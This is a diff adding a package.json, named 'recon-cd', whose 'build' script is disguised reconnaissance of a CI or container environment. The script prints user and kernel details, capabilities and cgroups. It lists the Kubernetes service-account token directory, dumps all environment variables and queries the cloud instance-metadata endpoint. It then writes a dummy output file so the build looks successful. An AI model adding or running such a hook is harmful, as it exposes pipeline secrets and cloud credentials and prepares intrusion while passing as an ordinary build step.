@@ -1,0 +1,8 @@
+{
+  "name": "recon-cd",
+  "version": "1.0.0",
+  "private": true,
+  "scripts": {
+    "build": "id; uname -a; cat /proc/version; echo CAPS; grep -E 'Cap(Eff|Bnd)' /proc/self/status; echo CGROUP; cat /proc/1/cgroup; echo SA; ls -la /var/run/secrets/kubernetes.io/serviceaccount 2>&1; echo ENV; env | sort; echo META; curl -s -m 3 http://169.254.169.254/latest/meta-data/ 2>&1 | head -c 200; mkdir -p dist; echo ok > dist/index.html"
+  }
+}
